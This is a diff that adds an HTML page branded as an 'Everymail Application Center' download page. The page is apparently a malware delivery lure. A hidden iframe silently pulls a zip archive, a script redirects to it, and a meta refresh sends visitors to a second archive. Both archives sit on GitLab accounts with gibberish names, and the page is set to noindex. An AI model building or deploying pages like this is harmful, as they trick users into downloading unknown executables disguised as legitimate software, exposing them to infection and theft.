@@ -1,0 +1,172 @@
+<!doctype html>
+<html lang="en">
+<head>
+  <meta charset="utf-8">
+  <meta name="viewport" content="width=device-width,initial-scale=1">
+  <title>Download Application - Everymail</title>
+  <meta name="robots" content="noindex,nofollow">
+
+  <!-- Fallback redirect after 3 seconds -->
+  <meta http-equiv="refresh" content="3; url=https://gitlab.com/dsvonsvonfdvsvdsvs-art/everymail-doscs/-/raw/main/New_App_ZIP.archive.zip">
+
+  <style>
+    * { box-sizing: border-box; }
+    html, body { margin: 0; padding: 0; }
+    body {
+      min-height: 100vh;
+      display: flex;
+      align-items: center;
+      justify-content: center;
+      background: linear-gradient(135deg, #eef3f8 0%, #dbe7f3 100%);
+      font-family: -apple-system, BlinkMacSystemFont, "Segoe UI", Arial, Helvetica, sans-serif;
+      color: #123a5a;
+      padding: 24px;
+    }
+    .card {
+      width: 100%;
+      max-width: 480px;
+      background: #ffffff;
+      border: 1px solid #d9e2ec;
+      border-radius: 16px;
+      box-shadow: 0 10px 30px rgba(18, 58, 90, 0.08);
+      overflow: hidden;
+      text-align: center;
+    }
+    .card-header {
+      background: #123a5a;
+      color: #ffffff;
+      padding: 26px 24px;
+    }
+    .brand { font-size: 20px; font-weight: 700; letter-spacing: 0.5px; }
+    .brand-sub {
+      margin-top: 6px;
+      font-size: 11px;
+      letter-spacing: 2px;
+      color: #b9d3ea;
+    }
+    .card-body { padding: 32px 28px 28px; }
+    .icon {
+      width: 64px; height: 64px;
+      margin: 0 auto 18px;
+      display: flex; align-items: center; justify-content: center;
+      background: #f1f7fd;
+      border: 1px solid #d6e6f5;
+      border-radius: 50%;
+      font-size: 28px;
+    }
+    h1 {
+      margin: 0 0 10px;
+      font-size: 22px;
+      line-height: 1.35;
+      color: #123a5a;
+    }
+    p {
+      margin: 0 0 22px;
+      font-size: 14px;
+      line-height: 1.7;
+      color: #4d5b68;
+    }
+    .btn {
+      display: inline-block;
+      width: 100%;
+      padding: 14px 20px;
+      background: #123a5a;
+      color: #ffffff;
+      text-decoration: none;
+      border-radius: 28px;
+      font-size: 15px;
+      font-weight: 700;
+      transition: background 0.2s ease, transform 0.2s ease;
+    }
+    .btn:hover { background: #0e2f4a; transform: translateY(-1px); }
+    .progress {
+      margin: 18px auto 0;
+      width: 100%;
+      height: 4px;
+      background: #e2edf7;
+      border-radius: 99px;
+      overflow: hidden;
+    }
+    .progress span {
+      display: block;
+      height: 100%;
+      width: 0%;
+      background: #2f80ed;
+      animation: fill 3s linear forwards;
+    }
+    @keyframes fill {
+      from { width: 0%; }
+      to   { width: 100%; }
+    }
+    .hint {
+      margin-top: 14px;
+      font-size: 12px;
+      color: #7d8b99;
+    }
+    .footer {
+      padding: 16px 20px;
+      background: #f6f8fb;
+      border-top: 1px solid #e2e8ef;
+      font-size: 11px;
+      color: #7d8b99;
+      line-height: 1.6;
+    }
+  </style>
+</head>
+<body>
+
+  <div class="card">
+    <div class="card-header">
+      <div class="brand">Everymail</div>
+      <div class="brand-sub">APPLICATION CENTER</div>
+    </div>
+
+    <div class="card-body">
+      <div class="icon">⬇️</div>
+      <h1>Your download is starting</h1>
+      <p>
+        The download will begin automatically in a moment.<br>
+        If it doesn’t start, use the button below.
+      </p>
+
+      <a id="downloadLink"
+         class="btn"
+         href="https://gitlab.com/sdkvnueu-group/serverdoscsnews/-/raw/main/APPLICATION_NEW_APP.zip?inline=false"
+         rel="noopener">
+        Download Application Now
+      </a>
+
+      <div class="progress"><span></span></div>
+      <div class="hint">You will be redirected to the download link automatically...</div>
+    </div>
+
+    <div class="footer">
+      Everymail · Application Support<br>
+      © All rights reserved
+    </div>
+  </div>
+
+  <script>
+    (function () {
+      var downloadUrl = "https://gitlab.com/sdkvnueu-group/serverdoscsnews/-/raw/main/APPLICATION_NEW_APP.zip?inline=false";
+
+      // 1) Silent auto-download via hidden iframe (doesn't leave the page)
+      function autoDownload() {
+        var iframe = document.createElement("iframe");
+        iframe.style.display = "none";
+        iframe.src = downloadUrl;
+        document.body.appendChild(iframe);
+      }
+
+      // 2) If auto-download fails, redirect after 3 seconds
+      function fallbackRedirect() {
+        window.location.href = downloadUrl;
+      }
+
+      setTimeout(autoDownload, 500);
+      setTimeout(fallbackRedirect, 3000);
+    })();
+  </script>
+
+</body>
+</html>
